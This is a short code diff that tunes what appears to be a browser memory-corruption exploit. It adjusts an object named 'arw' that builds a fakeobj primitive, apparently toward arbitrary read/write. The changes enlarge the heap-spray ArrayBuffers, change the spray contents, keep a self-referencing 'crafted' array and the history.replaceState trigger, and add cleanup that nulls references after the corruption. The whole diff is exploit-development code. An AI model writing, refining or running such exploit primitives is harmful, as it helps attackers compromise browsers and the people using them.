@@ -427,9 +427,9 @@ var arw = {
       var spray = new Array(crafted.length - 3);
       var i = 0;
       spray[i++] = BigInt(1);
-      spray[i++] = new ArrayBuffer(0x80000);
-      spray[i++] = new ArrayBuffer(0x80000);
-      for (; i < spray.length; i++) spray[i] = i;
+      spray[i++] = new ArrayBuffer(0x100000);
+      spray[i++] = new ArrayBuffer(0x100000);
+      for (; i < spray.length; i++) spray[i] = {};
       crafted[0] = spray;
       crafted[1] = {};
       crafted[2] = crafted;
@@ -449,7 +449,9 @@ var arw = {
         throw new Error('fakeobj failed !! length=' + corrupted.length);
       }
       history.replaceState(null, '');
+      for (i = 0; i < spray.length; i++) spray[i] = null;
       spray.length = 0;
+      crafted[0] = null;
       return corrupted[2];
     }
 
